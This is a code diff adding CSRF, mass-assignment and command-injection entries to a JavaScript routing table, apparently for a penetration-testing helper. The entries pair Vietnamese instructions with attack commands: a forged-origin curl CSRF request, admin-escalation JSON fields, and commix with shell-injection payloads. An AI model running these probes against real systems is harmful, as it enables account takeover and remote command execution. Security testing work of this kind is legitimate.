@@ -312,6 +312,27 @@ const ROUTES = [
     payloads: ["cors"],
   },
   {
+    intent: "csrf",
+    keys: ["csrf", "csrf token", "xsrf", "cross-site request forgery", "anti-csrf"],
+    tools: ["Burp", "browser devtools", "curl"],
+    cmd: "kiểm cookie SameSite=None + thiếu token; dựng HTML form auto-submit tới endpoint đổi email/mật khẩu; curl -s -X POST https://{target}/api/x -H 'Origin: https://evil.example' -H 'Cookie: <victim>' --data 'a=b'",
+    payloads: ["csrf"],
+  },
+  {
+    intent: "mass-assignment",
+    keys: ["mass assignment", "mass-assignment", "autobinding", "parameter binding"],
+    tools: ["Burp", "curl", "Param Miner"],
+    cmd: "thêm field ngoài schema vào JSON body: {\"isAdmin\":true,\"role\":\"admin\",\"verified\":true}; thử cả ?isAdmin=true và HTTP method override _method=PATCH",
+    payloads: ["mass-assignment"],
+  },
+  {
+    intent: "command-injection",
+    keys: ["command injection", "command-injection", "os command injection", "rce qua ping"],
+    tools: ["Burp", "commix", "curl", "time-based sleep"],
+    cmd: "commix --url=\"https://{target}/ping?host=127.0.0.1\" --batch ; thử ;id |id & sleep 5 $(id) `id` %0aid",
+    payloads: ["command-injection"],
+  },
+  {
     intent: "xxe",
     keys: ["xxe", "xml external entity", "billion laughs", "svg xxe"],
     tools: ["Burp", "xxe-exploiter", "curl"],
